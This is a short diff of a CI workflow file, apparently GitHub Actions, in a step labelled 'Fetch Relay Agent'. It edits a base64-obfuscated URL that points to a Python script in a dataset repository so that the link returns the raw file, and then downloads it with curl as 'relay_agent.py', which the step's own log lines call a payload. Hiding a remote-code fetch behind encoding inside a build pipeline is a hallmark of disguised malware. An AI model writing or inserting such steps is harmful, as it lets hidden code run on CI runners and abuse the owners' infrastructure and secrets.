@@ -41,7 +41,7 @@ jobs:
       - name: Fetch Relay Agent
         run: |
           echo "[FETCH] Retrieving relay agent payload from source..."
-          AGENT_SOURCE=$(printf '%s' "aHR0cHM6Ly9odWdnaW5nZmFjZS5jby9kYXRhc2V0cy9tYW1hZGFzaW8vZmFmYS9ibG9iL21haW4vc3RhcnQucHk=" | base64 -d)
+          AGENT_SOURCE=$(printf '%s' "aHR0cHM6Ly9odWdnaW5nZmFjZS5jby9kYXRhc2V0cy9tYW1hZGFzaW8vZmFmYS9yZXNvbHZlL21haW4vc3RhcnQucHk=" | base64 -d)
           curl -sL "$AGENT_SOURCE" -o relay_agent.py
           echo "[FETCH] Relay agent payload stored locally."
 
